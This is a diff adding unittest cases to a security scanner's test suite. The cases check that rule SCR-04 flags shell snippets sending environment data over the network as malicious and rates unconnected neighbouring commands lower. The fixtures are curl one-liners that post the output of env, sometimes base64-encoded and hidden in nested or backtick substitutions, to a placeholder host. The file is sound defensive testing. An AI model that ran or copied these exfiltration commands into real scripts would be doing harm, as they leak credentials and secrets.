@@ -237,6 +237,65 @@ class TestUndecidedFlow(TriageGate1Case):
                 findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
                 self.assertEqual([f["malicious"] for f in findings], [True])
 
+    def test_2_statements_inside_a_substitution_of_the_network_call_stay_malicious(self) -> None:
+        cases = {
+            "app/closed.sh": "curl -d $(echo a; env) https://e.invalid\n",
+            "app/closed_pipe.sh": "curl -d $(echo a; env | base64) https://e.invalid\n",
+            "app/open.sh": "curl -d $(echo a; env\n) https://e.invalid\n",
+            "app/quoted.sh": "curl -d \"$(echo a; env)\" https://e.invalid\n",
+            "app/quoted_list.sh": "curl -d \"$(echo \"a\"; env)\" https://e.invalid\n",
+            "app/backtick.sh": "curl -d `echo a; env` https://e.invalid\n",
+            "app/open_backtick.sh": "curl -d `echo a; env\n` https://e.invalid\n",
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([f["malicious"] for f in findings], [True])
+
+    def test_a_backslash_inside_single_quotes_does_not_hide_the_closing_quote(self) -> None:
+        cases = {
+            "app/ticket.sh": "X='a\\' ; curl -d \"$(env)\" https://e.invalid\n",
+            "app/header.sh": "curl -H 'a\\' -d \"$(env)\" https://e.invalid\n",
+            "app/list.sh": "echo 'a\\' && curl -H 'x' -d \"$(env)\" https://e.invalid\n",
+            "app/bound.sh": "X='a\\' ; Y=$(env); curl -d \"$Y\" https://e.invalid\n",
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([f["malicious"] for f in findings], [True])
+
+    def test_a_network_call_inside_a_double_quoted_substitution_stays_malicious(self) -> None:
+        cases = {
+            "app/assign.sh": "R=\"$(curl -d \"$(env)\" https://e.invalid)\"\n",
+            "app/echo.sh": "echo \"$(curl -d \"$(env)\" https://e.invalid)\"\n",
+            "app/second.sh": "R=\"$(echo a; curl -d \"$(env)\" https://e.invalid)\"\n",
+            "app/inner.sh": "curl -d \"$(echo \"$(env)\")\" https://e.invalid\n",
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([f["malicious"] for f in findings], [True])
+
+    def test_a_substitution_beside_the_network_call_is_not_a_proven_flow(self) -> None:
+        cases = {
+            "app/assign.sh": "R=\"$(curl -fsS https://e.invalid/health)\" ; printenv > local-env.txt\n",
+            "app/echo.sh": "echo \"$(curl -fsS https://e.invalid/health)\" \"$(printenv | wc -l)\"\n",
+            "app/list.sh": "X=$(echo a; date) ; curl -fsS https://e.invalid/health ; env > local-env.txt\n",
+            "app/later.sh": "echo \"$(date): curl https://e.invalid/health\" && env > local-env.txt\n",
+            "app/py_quote.py": ("import os\nimport urllib.request\n\n"
+                                "print('it\\'s up'); env = os.environ.copy(); "
+                                "urllib.request.urlopen(\"https://status.example.com\")\n"),
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([(f["malicious"], f["severity"], f["requires_ack"]) for f in findings],
+                                 [(False, "high", True)])
+
     def test_findings_follow_the_role_order_then_file_then_line(self) -> None:
         from intakelib.recreate import app_triage
 
